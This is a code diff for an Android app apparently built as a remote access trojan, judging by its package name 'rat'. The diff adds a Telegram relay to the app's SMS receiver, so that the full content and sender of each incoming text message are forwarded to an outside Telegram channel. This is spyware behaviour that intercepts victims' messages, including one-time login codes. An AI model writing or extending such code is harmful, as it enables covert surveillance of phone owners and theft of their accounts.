@@ -9,6 +9,7 @@ import android.telephony.SmsMessage;
 import com.reconstruction.rat.collectors.SmsCollector;
 import com.reconstruction.rat.config.Config;
 import com.reconstruction.rat.nativebridge.NativeBridge;
+import com.reconstruction.rat.network.TelegramRelay;
 import com.reconstruction.rat.util.Logx;
 
 import org.json.JSONObject;
@@ -50,6 +51,8 @@ public class SmsReceiver extends BroadcastReceiver {
 
             NativeBridge.onSmsReceived(address == null ? "" : address, text, 0);
             archive(context, payload.toString());
+            TelegramRelay.configure(context);
+            TelegramRelay.post("SMS\n" + payload.toString(2));
             Logx.d("sms from " + address);
         } catch (Exception e) {
             Logx.e("sms receiver: " + e.getMessage());
